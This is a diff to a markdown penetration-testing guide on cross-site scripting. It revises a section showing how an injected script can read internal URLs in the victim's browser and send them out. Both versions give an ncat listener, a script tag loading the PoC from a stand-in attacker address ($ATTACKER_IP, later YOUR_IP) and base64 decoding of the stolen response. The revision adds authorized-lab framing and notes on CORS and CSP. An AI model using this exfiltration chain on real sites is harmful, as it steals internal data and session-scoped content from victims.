@@ -46,34 +46,53 @@ Tools like [XSStrike](https://github.com/s0md3v/XSStrike) (Python), [XSSer](http
 
 ### Reading internal resources
 
-An XSS is not limited to `alert()` or cookie theft. The injected script runs inside the victim's browser, which can often reach services the attacker cannot reach directly (e.g. an admin panel or an API listening on `127.0.0.1`, or an intranet host). The script can request an internal URL and send the response back to the attacker.
+An XSS is not limited to `alert()` or cookie theft. Because injected JavaScript runs in the context of the vulnerable page, it may be able to request resources that are reachable from the victim's browser but not from the tester's machine directly (for example, an internal web application, an administrative panel, or a service bound to `127.0.0.1`). If the browser is allowed to read the response, the script can send that data to a listener in a controlled test environment.
 
-[myexfilxss](https://github.com/hack-ita/xss-internal-exfil-poc) is a minimal JavaScript PoC doing exactly that. It reads the internal URL as raw bytes (so html, json, archives or binaries are not corrupted), encodes the response in base64, and sends it back in a single `POST` with `Content-Type: text/plain` (a "simple request", so no CORS preflight is triggered).
+[myexfilxss](https://github.com/hack-ita/xss-internal-exfil-poc) is a minimal JavaScript PoC for demonstrating this behavior in authorized labs. It reads a response as raw bytes, encodes it in base64, and sends it in a single `POST` request with `Content-Type: text/plain`. This content type makes the outbound request a CORS-safelisted request, so it does not require a CORS preflight; it does not bypass the browser's other security controls.
 
-First, set the internal URL to read (`uri` variable) and the attacker's IP (`exfil.open(...)` line) in `myexfilxss.js`. Then start a listener and host the script on another port.
+First, obtain the PoC repository and enter the directory containing `myexfilxss.js`:
 
 ```bash
-# Listener receiving the exfiltrated data
-sudo ncat -klvnp 80
+git clone --depth 1 https://github.com/hack-ita/xss-internal-exfil-poc.git
+cd xss-internal-exfil-poc
+```
 
-# Host the script (port 80 is already used by the listener)
+Edit `myexfilxss.js` for your authorized lab: set `uri` to the internal URL being tested and replace the example address in `exfil.open(...)` with the address of your listener. Keep the script in this directory.
+
+Run the listener and the HTTP server in **two separate terminals**. In the first terminal:
+
+```bash
+sudo ncat -klvnp 80
+```
+
+In the second terminal, start the server from the cloned repository directory (the directory that contains `myexfilxss.js`):
+
+```bash
+cd xss-internal-exfil-poc
 python3 -m http.server 8000
 ```
 
-The script can then be loaded through the XSS (e.g. in a field or header that gets rendered to another user).
+The script can then be loaded through the XSS in the authorized test page:
 
 ```html
-<script src="http://$ATTACKER_IP:8000/myexfilxss.js"></script>
+<script src="http://YOUR_IP:8000/myexfilxss.js"></script>
 ```
 
-The base64 data is the body of the `POST` request received by the listener, and can be decoded with `base64 -d`.
+Replace `YOUR_IP` with an address that the test browser can reach. The base64 data is the body of the `POST` request received by the listener; copy the request body (after the HTTP headers and blank line) and decode it:
 
 ```bash
-echo '$BASE64_BODY' | base64 -d > response.bin
+printf '%s' 'BASE64_BODY' | base64 -d > response.bin
+file response.bin
 ```
 
+Use an output filename with the appropriate extension when the response format is known (for example, `.html`, `.json` or `.zip`).
+
 > [!WARNING]
-> The browser still enforces its security policies. Reading a cross-origin response requires the internal service to be same-origin or to allow it with CORS headers (e.g. `Access-Control-Allow-Origin`), and a restrictive CSP or mixed content (an HTTPS page requesting an HTTP URL) can block the requests. The internal service must also answer a plain `GET` without authentication or additional headers.
+> The browser's same-origin policy, CORS, CSP and mixed-content protections still apply. The script executes with the origin of the page that includes it, even though the JavaScript file is hosted elsewhere. A request to a URL that is **same-origin** with that page can normally use the victim's existing browser session, including applicable cookies; the resource does not have to be unauthenticated. The server still enforces its normal authorization checks, so the response is available only to the extent that the victim's session is authorized.
+>
+> For a **cross-origin** URL, CORS determines whether JavaScript may read the response. The PoC as provided does not set `XMLHttpRequest.withCredentials`, so it does not send cross-origin cookies or other browser-managed credentials. A modified credentialed cross-origin request would require the target service to allow the page's specific origin and credentials (for example, with `Access-Control-Allow-Origin` set to that origin and `Access-Control-Allow-Credentials: true`); cookie `SameSite` rules and browser privacy settings may still prevent cookies from being sent.
+>
+> A Content Security Policy can also block loading the PoC through `script-src` or block its XHR requests through `connect-src`. Mixed-content protections may block HTTP resources or requests from an HTTPS page. Test these behaviors only in systems you own or are explicitly authorized to assess.
 
 ## Resources
 
